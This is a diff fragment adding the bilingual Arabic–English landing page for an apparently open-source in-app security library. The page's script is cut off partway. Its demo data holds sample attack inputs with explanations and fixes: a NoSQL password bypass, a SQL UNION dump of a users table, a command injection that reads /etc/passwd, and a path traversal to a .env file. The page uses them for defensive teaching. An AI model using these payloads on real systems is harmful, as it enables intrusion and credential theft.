+      <button class="btn en" id="lang" aria-label="Language">English</button>
+      <a class="btn gold" href="#start" data-en="Start free">ابدأ مجانًا</a>
+      <a class="btn sq" href="https://github.com/wiqa-dev" aria-label="GitHub" target="_blank" rel="noopener"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 .5a11.5 11.5 0 0 0-3.64 22.41c.58.1.79-.25.79-.56v-2c-3.2.7-3.88-1.37-3.88-1.37-.52-1.34-1.28-1.69-1.28-1.69-1.05-.72.08-.7.08-.7 1.15.08 1.76 1.19 1.76 1.19 1.03 1.76 2.7 1.25 3.36.96.1-.75.4-1.25.73-1.54-2.55-.29-5.24-1.28-5.24-5.69 0-1.26.45-2.29 1.19-3.1-.12-.29-.52-1.46.11-3.05 0 0 .97-.31 3.17 1.18a11 11 0 0 1 5.77 0c2.2-1.49 3.17-1.18 3.17-1.18.63 1.59.23 2.76.11 3.05.74.81 1.19 1.84 1.19 3.1 0 4.42-2.69 5.39-5.25 5.68.41.36.78 1.06.78 2.14v3.17c0 .31.21.67.8.56A11.5 11.5 0 0 0 12 .5Z"/></svg></a>
+      <button class="burger" id="burger" aria-label="Menu" aria-expanded="false"><svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+    </div>
+  </div>
+  <div class="mnav" id="mnav"><a href="#why" data-en="Why inside">ليه من جوه</a><a href="#catalog" data-en="Vulnerabilities">الثغرات</a><a href="#accuracy" data-en="Accuracy">الدقة</a><a href="#start" data-en="Start">ابدأ</a><a href="#report" data-en="Monthly report">التقرير الشهري</a><a href="#faq" data-en="FAQ">أسئلة</a><a href="https://wiqa.shift-agency.net/security.html" data-en="Report a flaw">بلّغ عن ثغرة</a></div>
+  <div class="prog" aria-hidden="true"><i id="prog"></i></div>
+</header>
+
+<main id="main">
+<div class="wrap">
+  <section class="hero">
+    <div class="copy-col">
+      <a class="chip" href="#start"><b data-en="New">جديد</b><span data-en="Wiqa is now on Node.js too">وِقاء بقت متاحة لـ Node.js كمان</span> <span aria-hidden="true">→</span></a>
+      <h1 data-en="Know who tried,<br>from where, <span class='g'>and how to close it.</span>">اعرف مين حاول،<br>ومنين،<br><span class="g">وإزاي تقفلها.</span></h1>
+      <p class="lead" data-en="Wiqa is an open-source security library that <b>runs inside your app, not in front of it</b>. It sees the exact command your code is about to send to the database or the server, <b>stops the attack before it runs</b>, and tells you what happened in plain words.">وِقاء مكتبة حماية مفتوحة المصدر <b>بتشتغل جوه تطبيقك مش قدّامه</b>. بتشوف الأمر اللي الكود بتاعك هيبعته للداتابيز أو للسيرفر بالظبط، <b>وبتوقف الهجمة قبل ما تتنفذ</b>، وبتشرح لك اللي حصل بالعربي.</p>
+      <div class="cmdbar" role="group">
+        <div class="seg" role="tablist"><button role="tab" aria-selected="true" data-c="pip install wiqa">Python</button><button role="tab" aria-selected="false" data-c="npm install wiqa">Node.js</button></div>
+        <div class="cmd"><i>$</i><span id="cmd">pip install wiqa</span></div>
+        <button class="copy" data-copy="#cmd" aria-label="Copy"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V6a2 2 0 0 1 2-2h9"/></svg></button>
+      </div>
+      <div class="cta"><a class="btn gold" href="#start" data-en="Try it in your project">جرّب وِقاء في مشروعك</a><a class="btn" href="https://github.com/wiqa-dev" target="_blank" rel="noopener" data-en="View on GitHub →">الكود على GitHub ←</a></div>
+      <div class="facts">
+        <span><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12 5 5 9-10"/></svg><i style="font-style:normal" data-en="Free and open source">مجانية ومفتوحة المصدر</i></span>
+        <span><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12 5 5 9-10"/></svg><i style="font-style:normal" data-en="Python 3.10+ or Node.js 20+">بايثون 3.10 أو Node.js 20 أو أحدث</i></span>
+        <span class="counter" role="status"><i></i><em style="font-style:normal" data-en="Attacks stopped in front of you:">هجمة اتوقفت قدّامك:</em> <b id="cnt">0</b></span>
+      </div>
+    </div>
+
+    <div class="insp" aria-label="Wiqa live inspector">
+      <div class="ih"><div class="l"><b data-en="Try an attack">جرّب هجمة</b><span class="env">mode="block"</span></div><span class="live"><i></i><em style="font-style:normal" data-en="Active">شغالة</em></span></div>
+      <div class="pick" id="pick" role="tablist"></div>
+      <div class="ititle"><h2 id="ttl"></h2><span class="pill scan" id="pill"></span></div>
+      <div class="trace" aria-hidden="true">
+        <div class="ln a"></div><div class="ln b"></div><div class="dot" id="dot"></div>
+        <div class="nd" id="n1"><div class="c">1</div><span></span></div>
+        <div class="nd" id="n2"><div class="c">2</div><span></span></div>
+        <div class="nd" id="n3"><div class="c"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linejoin="round"><path d="M12 2.5 4.5 5.5v5.6c0 4.7 3.1 8.5 7.5 10.4 4.4-1.9 7.5-5.7 7.5-10.4V5.5L12 2.5Z"/></svg></div><span></span></div>
+        <div class="nd" id="n4"><div class="c">4</div><span></span></div>
+      </div>
+      <div class="secs" aria-live="polite">
+        <div class="sec" id="s1"><div class="sl"><b>1</b><span id="l1"></span></div><pre id="sent"></pre></div>
+        <div class="sec" id="s2"><div class="sl"><b>2</b><span id="l2"></span></div><pre id="run"></pre><p id="why"></p></div>
+        <div class="sec" id="s3"><div class="sl"><b>3</b><span id="l3"></span></div><div class="dec"><span class="pill good" id="pdec"></span><span class="ref" id="ref"></span></div><p class="fixl" id="fix" style="margin-top:8px"></p><div class="logl" id="log"></div></div>
+      </div>
+    </div>
+  </section>
+</div>
+
+<section class="how" aria-label="How it works"><div class="wrap">
+  <div class="it"><span class="k">01</span><div><h3 data-en="It sees">بتشوف</h3><p data-en="Watches the real commands leaving your code for the database and the server.">بتراقب الأوامر الفعلية اللي بتخرج من كودك للداتابيز والسيرفر.</p></div></div>
+  <div class="it"><span class="k">02</span><div><h3 data-en="It stops">بتوقف</h3><p data-en="Cuts the attack before it runs, from inside the app itself.">بتقطع الهجمة قبل ما تتنفذ، من جوه التطبيق نفسه.</p></div></div>
+  <div class="it"><span class="k">03</span><div><h3 data-en="It explains">بتشرح</h3><p data-en="A report in Arabic and English: who tried, from where, and how to close the hole.">تقرير بالعربي والإنجليزي: مين حاول، ومنين، وإزاي تقفل الثغرة.</p></div></div>
+</div></section>
+
+<div class="mq" aria-label="Works with"><div class="cap">WORKS WITH · شغالة مع</div><div class="row" id="mq1"></div><div class="row" id="mq2"></div></div>
+
+<section class="metrics" aria-label="Numbers"><div class="wrap">
+  <div class="m"><b data-n="19">0</b><span data-en="vulnerability types it closes, each with its own page">نوع ثغرة بتقفلها، ولكل نوع صفحة</span></div>
+  <div class="m"><b data-n="0">0</b><span data-en="texts wrongly stopped, out of 84,344 real Arabic texts">نص اتوقف غلط من 84,344 نص عربي حقيقي</span></div>
+  <div class="m"><b data-n="593">0</b><span data-en="automated tests: 292 in Python and 301 in Node">اختبار آلي: 292 في بايثون و301 في Node</span></div>
+  <div class="m"><b data-n="2">0</b><span data-en="languages, one idea: Python and Node.js">لغتين وفكرة واحدة: بايثون وNode.js</span></div>
+</div></section>
+
+<section class="s" id="why"><div class="wrap">
+  <header class="sh rv"><span class="ey">01 · WHY INSIDE</span><h2 data-en="It sits inside, so it does not guess.">قاعدة جوه، فمش محتاجة تخمّن.</h2><p data-en="Protection in front of the app sees only the request text. Wiqa sees exactly where that text ended up, so it stops real attacks and leaves your customers alone.">الحماية اللي قدّام التطبيق بتشوف نص الطلب بس. وِقاء بتشوف النص ده راح فين بالظبط، فبتوقف الهجمة الحقيقية وبتسيب عملاءك في حالهم.</p></header>
+  <div class="lab rv">
+    <div class="ctl">
+      <div class="grp"><span data-en="Protection">مكان الحماية</span><div class="seg2" id="gMode"><button data-v="out" aria-selected="false" data-en="Outside (a WAF)">من برا (WAF)</button><button data-v="in" aria-selected="true" data-en="Wiqa inside">وِقاء من جوه</button></div></div>
+      <div class="grp"><span data-en="Request">الطلب</span><div class="seg2" id="gReq"><button data-v="normal" aria-selected="true" data-en="Normal request">طلب عادي</button><button data-v="attack" aria-selected="false" data-en="Ordinary-looking attack">هجمة شكلها عادي</button></div></div>
+    </div>
+    <div class="flow" id="flow">
+      <div class="ln2"></div>
+      <div class="appbox" aria-hidden="true"><span id="appl"></span></div>
+      <div class="fn" style="grid-column:1"><div class="ic"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c3 3 3 15 0 18M12 3c-3 3-3 15 0 18"/></svg></div><small id="f0"></small></div>
+      <div class="fn guard" id="gOut" style="grid-column:2"><div class="ic"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><rect x="4" y="3" width="16" height="18" rx="1"/><path d="M4 9h16M4 15h16M12 3v6M8 9v6M16 9v6M12 15v6"/></svg></div><small id="f1"></small></div>
+      <div class="fn" style="grid-column:3"><div class="ic"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="m8 7-5 5 5 5M16 7l5 5-5 5M14 5l-4 14"/></svg></div><small id="f2"></small></div>
+      <div class="fn guard" id="gIn" style="grid-column:4"><div class="ic"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linejoin="round"><path d="M12 2.5 4.5 5.5v5.6c0 4.7 3.1 8.5 7.5 10.4 4.4-1.9 7.5-5.7 7.5-10.4V5.5L12 2.5Z"/><path d="m8.8 12 2.4 2.4 4.2-4.6" stroke-linecap="round"/></svg></div><small id="f3"></small></div>
+      <div class="fn" style="grid-column:5"><div class="ic"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><ellipse cx="12" cy="6" rx="8" ry="3"/><path d="M4 6v6c0 1.7 3.6 3 8 3s8-1.3 8-3V6M4 12v6c0 1.7 3.6 3 8 3s8-1.3 8-3v-6"/></svg></div><small id="f4"></small></div>
+      <i class="pkt" id="pkt"></i>
+    </div>
+    <div class="res" aria-live="polite">
+      <div><div class="k" data-en="What the user sent">اللي المستخدم بعته</div><code id="rq"></code></div>
+      <div><div class="k" data-en="What reached the database">اللي وصل للداتابيز</div><code id="rs"></code></div>
+      <div class="vd" id="vd"><div class="k" data-en="Result">النتيجة</div><h3 id="vt"></h3><p id="vp"></p></div>
+    </div>
+  </div>
+  <div class="cmp rv">
+    <div class="cc"><h3 data-en="Protection from outside (a WAF)">حماية من برا (WAF)</h3>
+      <ul><li data-en="Sees a name like O'Brien with a quote in it, and may block it.">بتشوف اسم زي O'Brien فيه علامة تنصيص، فممكن توقفه.</li><li data-en="Worries about the word SELECT in an ordinary comment.">بتقلق من كلمة SELECT في تعليق عادي.</li><li data-en="You have to choose: tighten it and block real people, or loosen it and let attacks through.">لازم تختار: يا تشدّها فتوقف ناس حقيقيين، يا ترخيها فتعدّي هجمات.</li></ul>
+      <code>name=O'Brien</code><small data-en="To it: a quote means suspicion.">بالنسبالها: علامة تنصيص يعني شبهة.</small></div>
+    <div class="cc in"><h3 data-en="Wiqa from inside">وِقاء من جوه</h3>
+      <ul><li data-en="Sees the final command after your code has built it.">بتشوف الأمر النهائي بعد ما الكود بتاعك بناه.</li><li data-en="If the value travels as a parameter, there is no attack, whatever the user typed.">لو القيمة رايحة كـ parameter، مفيش هجمة مهما المستخدم كتب.</li><li data-en="Stops only when the user's text changes the shape of the command itself.">بتوقف بس لما كلام المستخدم يغيّر شكل الأمر نفسه.</li></ul>
+      <code>WHERE name = :name    -- "O'Brien"</code><small data-en="An ordinary parameter: it passes and nobody notices.">parameter عادي: يعدّي من غير ما حد يحس.</small></div>
+  </div>
+</div></section>
+
+<section class="s" id="catalog"><div class="wrap">
+  <header class="sh rv"><span class="ey">02 · COVERAGE</span><h2 data-en="What it closes, exactly.">بتقفل إيه بالظبط.</h2><p data-en="Each one has a page on how the attack works, what Wiqa does, and how to close it in your own code.">كل نوع ليه صفحة بتشرح الهجمة بتشتغل إزاي، ووِقاء بتعمل إيه، وتقفلها في الكود بتاعك إزاي.</p></header>
+  <div class="chips rv" id="chips" role="group">
+    <button aria-pressed="true" data-f="all" data-en="All">الكل</button><button aria-pressed="false" data-f="r" data-en="Injection">الحقن</button><button aria-pressed="false" data-f="y" data-en="Access">الوصول</button><button aria-pressed="false" data-f="g" data-en="Settings">الإعدادات</button><span class="n" id="vn"></span>
+  </div>
+  <div class="grid rv sp" id="vgrid"></div>
+</div></section>
+
+<section class="s" id="accuracy"><div class="wrap">
+  <header class="sh rv"><span class="ey">03 · ACCURACY</span><h2 data-en="The Arabic text benchmark">اختبار النصوص العربي</h2><p data-en="The worst thing protection can do is block a real customer, so we run these before every release.">أسوأ حاجة تعملها حماية إنها توقف عميل حقيقي. عشان كده بنعدّي النصوص دي قبل كل إصدار.</p></header>
+  <div class="acc">
+    <div class="rv">
+      <div class="big" aria-hidden="true">0</div>
+      <p class="sub"><span data-en="texts stopped by mistake, out of">نص اتوقف غلط، من</span> <b id="tot">84,344</b> <span data-en="real Arabic texts run through every check.">نص عربي حقيقي عدّوا على كل الفحوصات.</span></p>
+      <p class="note" data-en="With 292 automated tests in Python and 301 in Node. Try it yourself:">ومعاها 292 اختبار آلي في بايثون و301 في Node. جرّبها بنفسك:</p>
+      <div class="run"><code id="bcmd">python -m bench.arabic_false_positives</code><button class="copy" data-copy="#bcmd" aria-label="Copy"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V6a2 2 0 0 1 2-2h9"/></svg></button></div>
+    </div>
+    <div class="tbl rv" id="tbl"></div>
+  </div>
+</div></section>
+
+<section class="s" id="start"><div class="wrap">
+  <header class="sh rv"><span class="ey">04 · QUICK START</span><h2 data-en="Two lines of code. Start by watching.">سطرين كود، وابدأ بالمراقبة.</h2><p data-en="At first nothing changes for your users. Read the log for a week, and close the gate when you trust it.">في الأول مفيش حاجة بتتغير على المستخدمين. اتفرّج على اللوج أسبوع، ولما تطمن اقفل.</p></header>
+  <div class="start">
+    <ol class="steps rv">
+      <li><span class="n">1</span><div><h3 data-en="Install it">نزّلها</h3><p data-en="Python 3.10 or newer, or Node.js 20 or newer, with no other packages pulled in.">بايثون 3.10 أو أحدث، أو Node.js 20 أو أحدث. ومن غير أي مكتبات تانية بتنزل معاها.</p></div></li>
+      <li><span class="n">2</span><div><h3 data-en="Add it in monitor mode">ركّبها وخليها تراقب</h3><p data-en="Every attempt is logged in Arabic and English with its fix.">كل محاولة بتتسجل في اللوج بالعربي والإنجليزي ومعاها الحل.</p></div></li>
+      <li><span class="n">3</span><div><h3 data-en="When you trust it, close the gate">لما تطمن، اقفل</h3><p data-en="Change one word. The attack gets a 403 with a reference number, and the details stay in your own log.">غيّر كلمة واحدة. الهجمة تاخد 403 ومعاها رقم مرجع، والتفاصيل تفضل في اللوج عندك بس.</p></div></li>
+    </ol>
+    <div class="term rv">
+      <div class="tb"><div class="seg" role="tablist" id="tt"><button role="tab" aria-selected="true" data-t="py">Python</button><button role="tab" aria-selected="false" data-t="js">Node.js</button></div><button class="copy" id="tcopy" aria-label="Copy" style="border:0;height:40px"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V6a2 2 0 0 1 2-2h9"/></svg></button></div>
+      <div class="fw" id="fw" role="tablist"></div>
+      <pre id="tp"></pre>
+    </div>
+  </div>
+</div></section>
+
+<section class="s" id="report"><div class="wrap">
+  <div class="rep">
+    <div class="rv">
+      <span class="ey">05 · MONTHLY REPORT</span>
+      <h2 class="h2" data-en="A monthly report, in Arabic, for the site owner.">تقرير شهري بالعربي لصاحب الموقع.</h2>
+      <p class="lead" data-en="A site owner does not need to be a developer to see what their site was protected from. One page a month: how many attempts, how many were stopped, what kinds, and the most attacked pages.">صاحب الموقع مش لازم يكون مبرمج عشان يعرف موقعه اتحمى من إيه. كل شهر صفحة واحدة: كام محاولة، كام اتوقفت، أنواعها، وأكتر الصفحات اللي اتهاجمت.</p>
+      <ul>
+        <li><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12 5 5 9-10"/></svg><span data-en="It never records what the attacker typed or any customer data.">من غير ما تسجّل اللي المهاجم كتبه ولا أي بيانات عملاء.</span></li>
+        <li><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12 5 5 9-10"/></svg><span data-en="Clear numbers, no technical jargon.">أرقام واضحة من غير مصطلحات تقنية.</span></li>
+      </ul>
+      <a class="btn" href="https://wiqa.shift-agency.net/report.html" target="_blank" rel="noopener" data-en="See a full sample →">شوف مثال كامل ←</a>
+    </div>
+    <div class="paper rv" aria-label="Sample report">
+      <div class="ph"><h3 data-en="Protection report: November">تقرير الحماية: نوفمبر</h3><small data-en="Sample, made-up numbers">مثال، أرقام تجريبية</small></div>
+      <p class="sm" data-en="This month Wiqa handled 1,284 attempts on your site and stopped 1,261 of them before they reached your code or database.">الشهر ده وِقاء اتعامل مع 1,284 محاولة على موقعك، ووقف 1,261 منهم قبل ما يوصلوا للكود أو للداتابيز.</p>
+      <div class="bars">
+        <div class="br"><span data-en="SQL injection">حقن أوامر SQL</span><i style="--w:100%"></i><b>512</b></div>
+        <div class="br"><span data-en="Password guessing">تخمين باسوردات</span><i style="--w:63%;--col:#d49a2c"></i><b>321</b></div>
+        <div class="br"><span data-en="Forbidden files">فتح ملفات ممنوعة</span><i style="--w:42%"></i><b>214</b></div>
+        <div class="br"><span data-en="XSS">زرع كود في الصفحات</span><i style="--w:26%"></i><b>133</b></div>
+      </div>
+    </div>
+  </div>
+</div></section>
+
+<section class="s" id="faq"><div class="wrap">
+  <header class="sh rv"><span class="ey">06 · FAQ</span><h2 data-en="Common questions.">أسئلة بتتسأل كتير.</h2></header>
+  <div class="faq rv">
+    <details open><summary data-en="Will it affect real users?">هل وِقاء هتأثر على المستخدمين الحقيقيين؟</summary><div class="a" data-en="Start in monitor mode <code>mode='monitor'</code>: it only logs and blocks nothing. When you trust it, switch to <code>mode='block'</code>. 84,344 real Arabic texts passed through it with zero wrong stops.">ابدأ بوضع المراقبة <code>mode="monitor"</code>: بتسجّل بس ومش بتوقف حاجة. ولما تطمن غيّر لـ <code>mode="block"</code>. وعدّينا 84,344 نص عربي حقيقي من غير ولا إيقاف غلط.</div></details>
+    <details><summary data-en="Does customer data leave my server?">بيانات عملائي بتخرج من السيرفر؟</summary><div class="a" data-en="No. Customer data never leaves your server, and the technical details stay in your own log.">لأ. بيانات عملائك مبتخرجش من سيرفرك، والتفاصيل التقنية بتفضل في اللوج عندك بس.</div></details>
+    <details><summary data-en="What is the difference from a WAF?">إيه الفرق بينها وبين الـ WAF؟</summary><div class="a" data-en="A WAF sits in front of the app and sees only the request text. Wiqa sits inside it and sees the final command heading to the database, so it can tell a name like O'Brien from a real attack.">الـ WAF قدّام التطبيق وبيشوف نص الطلب بس. وِقاء جوه التطبيق وبتشوف الأمر النهائي اللي رايح للداتابيز، فبتفرّق بين اسم زي O'Brien وهجمة حقيقية.</div></details>
+    <details><summary data-en="What does it work with?">بتشتغل مع إيه؟</summary><div class="a" data-en="Python 3.10+ with FastAPI, Flask and Django. Node.js 20+ with Express, Fastify, NestJS, Next.js, Koa and Hono. Databases: PostgreSQL, MySQL, SQLite and MongoDB, through SQLAlchemy, Mongoose and Sequelize.">بايثون 3.10+ مع FastAPI وFlask وDjango. وNode.js 20+ مع Express وFastify وNestJS وNext.js وKoa وHono. وقواعد البيانات PostgreSQL وMySQL وSQLite وMongoDB، عن طريق SQLAlchemy وMongoose وSequelize.</div></details>
+    <details><summary data-en="License and privacy?">الرخصة والخصوصية؟</summary><div class="a" data-en="Free and open source under Apache-2.0. No cookies and no tracking on this site.">مجانية ومفتوحة المصدر تحت رخصة Apache-2.0. ومفيش كوكيز ولا تتبّع على الموقع ده.</div></details>
+    <details><summary data-en="Found a flaw in Wiqa itself?">لقيت ثغرة في وِقاء نفسها؟</summary><div class="a" data-en="Write to wiqa@shift-agency.net or open a private report on GitHub.">ابعتلنا على wiqa@shift-agency.net أو افتح بلاغ خاص على GitHub.</div></details>
+  </div>
+</div></section>
+
+<section class="final" id="contact">
+  <svg class="sh-bg" viewBox="0 0 24 24" fill="none" stroke="#34d399" stroke-width=".35" stroke-linejoin="round" aria-hidden="true"><path d="M12 2.5 4.5 5.5v5.6c0 4.7 3.1 8.5 7.5 10.4 4.4-1.9 7.5-5.7 7.5-10.4V5.5L12 2.5Z"/></svg>
+  <div class="wrap rv">
+    <h2 data-en="Want Wiqa on your site but no time to set it up?">عايز وِقاء على موقعك ومش فاضي تركّبها؟</h2>
+    <p data-en="Write to us. We will help you add it in monitor mode and read the log with you before you close the gate.">ابعتلنا. هنساعدك تركّبها في وضع المراقبة، ونقرا اللوج معاك قبل ما تقفل.</p>
+    <div class="cta"><a class="btn gold" href="mailto:wiqa@shift-agency.net?subject=Wiqa" dir="ltr">wiqa@shift-agency.net</a><a class="btn" href="https://wiqa.shift-agency.net/security.html" target="_blank" rel="noopener" data-en="Report a flaw">بلّغ عن ثغرة</a></div>
+  </div>
+</section>
+</main>
+
+<footer><div class="wrap">
+  <div class="fg">
+    <div><a class="brand" href="#"><svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#34d399" stroke-width="1.7" stroke-linejoin="round"><path d="M12 2.5 4.5 5.5v5.6c0 4.7 3.1 8.5 7.5 10.4 4.4-1.9 7.5-5.7 7.5-10.4V5.5L12 2.5Z" fill="rgba(52,211,153,.14)"/><path d="m8.8 12 2.4 2.4 4.2-4.6" stroke-linecap="round"/></svg><span data-en="Wiqa">وِقاء</span> <small>WIQA</small></a><p data-en="An open-source security library that runs inside your app and explains every attack in Arabic. Made in Egypt.">مكتبة حماية مفتوحة المصدر بتشتغل جوه تطبيقك وبتشرح كل هجمة بالعربي. اتعملت في مصر.</p></div>
+    <div><h4 data-en="Site">الموقع</h4><ul><li><a href="https://wiqa.shift-agency.net/vulnerabilities.html" data-en="Vulnerabilities">الثغرات</a></li><li><a href="https://wiqa.shift-agency.net/report.html" data-en="Monthly report">التقرير الشهري</a></li><li><a href="https://wiqa.shift-agency.net/security.html" data-en="Report a flaw">بلّغ عن ثغرة</a></li><li><a href="https://wiqa.shift-agency.net/privacy.html" data-en="Privacy">الخصوصية</a></li></ul></div>
+    <div><h4 data-en="Library">المكتبة</h4><ul><li><a href="https://github.com/wiqa-dev">GitHub</a></li><li><a href="https://pypi.org/project/wiqa/">PyPI</a></li><li><a href="https://github.com/wiqa-dev/wiqa-python/releases" data-en="Releases">الإصدارات</a></li></ul></div>
+    <div><h4 data-en="Contact">تواصل</h4><ul><li><a href="mailto:wiqa@shift-agency.net" dir="ltr">wiqa@shift-agency.net</a></li><li><a href="https://github.com/wiqa-dev/wiqa-python/security/advisories/new" data-en="Private report on GitHub">بلاغ خاص على GitHub</a></li></ul></div>
+  </div>
+  <div class="fb"><span data-en="© 2026 Wiqa. Code open under Apache-2.0.">© 2026 وِقاء. الكود مفتوح تحت رخصة Apache-2.0.</span><span data-en="No cookies and no tracking on this site.">مفيش كوكيز ولا تتبّع على الموقع ده.</span></div>
+</div></footer>
+
+<script>
+document.documentElement.classList.add('js');
+const $=id=>document.getElementById(id);
+const esc=s=>s.replace(/[&<>]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;'}[c]));
+const reduce=matchMedia('(prefers-reduced-motion:reduce)').matches;
+let lang='ar';const T=a=>a[lang==='ar'?0:1];
+const AR_TITLE='وِقاء | اعرف مين حاول، ومنين، وإزاي تقفلها',EN_TITLE='Wiqa | Know who tried, from where, and how to close it';
+const hooks=[];
+
+/* ---------- data ---------- */
+const A=[
+ {id:'R1',tag:'NoSQL injection',t:['دخول من غير باسورد','Sign in without a password'],sent:'POST /api/login  {"username": "admin", "password": {"$ne": ""}}',run:'db.users.find_one({"username": "admin", "password": {"$ne": ""}})',hl:'{"$ne": ""}',
+  why:['الباسورد المفروض يبقى نص، بس اللي وصل أمر MongoDB معناه «أي حاجة مش فاضية». لو عدّى، المهاجم يدخل كأدمن من غير ما يعرف الباسورد.','The password should be text. What arrived is a MongoDB operator meaning "anything that is not empty". Had it run, the attacker is in as admin without knowing the password.'],
+  fix:['الحل في الكود: خلي الحقل <b>password: str</b>.','The fix in your code: type the field as <b>password: str</b>.'],log:'nosql_injection field=password path=/api/login',ref:'9f3a1c2e'},
+ {id:'R2',tag:'SQL injection',t:['سحب جدول اليوزرز','Dump the users table'],sent:'GET /api/users?id=1 UNION SELECT username, password FROM users',run:'SELECT name, email FROM users WHERE id = 1 UNION SELECT username, password FROM users',hl:'UNION SELECT username, password FROM users',
+  why:['الرقم المفروض يبقى رقم، بس اللي وصل جزء من أمر SQL تاني. لو عدّى، المهاجم يسحب جدول اليوزرز كله.','The id should be a number. What arrived is a second SQL command. Had it run, the attacker would read the whole users table.'],
+  fix:['الحل في الكود: ابعت القيمة كـ <b>parameter</b> بدل ما تلزّقها في النص.','The fix in your code: pass the value as a <b>parameter</b> instead of gluing it into the string.'],log:'sql_injection field=id path=/api/users',ref:'4b7e90d1'},
+ {id:'R3',tag:'Command injection',t:['أمر على السيرفر','A command on the server'],sent:'POST /api/convert  {"file": "photo.png; cat /etc/passwd"}',run:'os.system("convert photo.png; cat /etc/passwd out.jpg")',hl:'; cat /etc/passwd',
+  why:['اسم الملف اتحط جوه أمر السيرفر، والفاصلة المنقوطة بتبدأ أمر تاني. لو عدّى، المهاجم يقرا ملفات النظام.','The file name was placed inside a server command, and the semicolon starts a second one. Had it run, the attacker reads system files.'],
+  fix:['الحل في الكود: استخدم <b>subprocess.run([...])</b> بقايمة arguments.','The fix in your code: use <b>subprocess.run([...])</b> with an argument list.'],log:'command_injection field=file path=/api/convert',ref:'c21a58fe'},
+ {id:'R5',tag:'Path traversal',t:['قراية ملف .env','Read the .env file'],sent:'GET /download?file=../../.env',run:'open("/app/uploads/../../.env")',hl:'../../.env',
+  why:['المسار طلع برّه فولدر الرفع. لو عدّى، المهاجم يقرا كلمات سر الداتابيز من ملف .env.','The path escaped the uploads folder. Had it run, the attacker reads your database secrets from the .env file.'],
+  fix:['الحل في الكود: اتأكد إن المسار النهائي <b>جوه فولدر الرفع</b> قبل ما تفتحه.','The fix in your code: check that the final path is <b>inside the uploads folder</b> before opening it.'],log:'path_traversal field=file path=/download',ref:'7d03e6aa'}
+];
+const V=[['r','R1','حقن MongoDB','MongoDB injection'],['r','R2','حقن SQL','SQL injection'],['r','R3','أوامر على السيرفر','Server commands'],['r','R4','زرع كود في الصفحات XSS','Cross-site scripting'],['r','R5','فتح ملفات ممنوعة','Path traversal'],['r','R6','طلبات لجوه شبكتك SSRF','Server-side request forgery'],['r','R7','تعليق السيرفر بـ regex','Regex denial of service'],['r','R8','بيانات بتشغّل كود','Unsafe deserialization'],['r','R9','هجمة متخزنة بتشتغل بعدين','Second-order injection'],
+ ['y','Y1','بيانات حد تاني',"Someone else's data"],['y','Y2','تخمين الباسورد','Password guessing'],['y','Y3','طلب مزوّر من موقع تاني','Cross-site request forgery'],['y','Y4','ملفات متنكرة','Disguised uploads'],['y','Y5','حقول زيادة','Mass assignment'],['y','Y6','تحويل لموقع تاني','Open redirect'],
+ ['g','G1','صفحات خطأ بتفضح','Leaky error pages'],['g','G2','إعدادات خطر','Risky settings'],['g','G3','تخزين الباسورد','Password storage'],['g','G4','توكن JWT','JWT tokens']];
+const BN=[['جمل بالفصحى','Modern Standard Arabic sentences','Tatoeba','Tatoeba',68967],['أسامي عربي','Arabic names','Wikidata','Wikidata',11967],['فقرات من ويكيبيديا','Wikipedia paragraphs','من 1,040 مقالة','from 1,040 articles',1625],['جمل بالمصري','Egyptian Arabic sentences','Tatoeba','Tatoeba',1607],['جمل بالمغربي','Moroccan Arabic sentences','Tatoeba','Tatoeba',117],['جمل صعبة كتبناها بإيدينا','Tricky sentences we wrote by hand','علامات تنصيص، شَرط، روابط','quotes, dashes, links',61]];
+const SN={
+ py:{FastAPI:'$ pip install wiqa\n\nfrom wiqa import WiqaMiddleware\n\napp.add_middleware(WiqaMiddleware, mode="monitor")\n# when you trust it: mode="block"',
+     Flask:'$ pip install wiqa\n\nfrom wiqa import WiqaWSGIMiddleware\n\napp.wsgi_app = WiqaWSGIMiddleware(app.wsgi_app, mode="monitor")\n# when you trust it: mode="block"',
+     Django:'$ pip install wiqa\n\n# wsgi.py\nfrom wiqa import WiqaWSGIMiddleware\n\napplication = WiqaWSGIMiddleware(get_wsgi_application(), mode="monitor")\n# when you trust it: mode="block"'},
+ js:{Express:"$ npm install wiqa\n\nconst wiqa = require('wiqa');  // first line of the app\n\napp.use(express.json());\napp.use(wiqa.express({ mode: 'monitor' }));\n// when you trust it: mode: 'block'",
